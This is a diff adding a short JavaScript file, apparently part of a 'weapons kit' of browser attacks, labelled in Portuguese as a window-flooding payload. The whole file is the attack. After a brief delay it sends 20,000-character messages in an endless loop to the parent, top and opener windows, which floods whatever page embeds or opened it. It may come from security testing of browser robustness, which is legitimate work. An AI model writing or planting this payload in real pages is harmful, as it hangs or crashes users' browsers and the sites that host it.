@@ -1,0 +1,2 @@
+import { painel, texto } from "/kit/armes.js";
+painel("painel", () => texto("inunda window")); setTimeout(() => { const alvo = [window.parent, window.top, window.opener].filter(Boolean); const grande = "x".repeat(20000); const c = new MessageChannel(); c.port1.onmessage = () => { for (let i = 0; i < 200; i++) for (const a of alvo) a.postMessage(grande, "*"); c.port2.postMessage(0); }; c.port2.postMessage(0); }, 100);
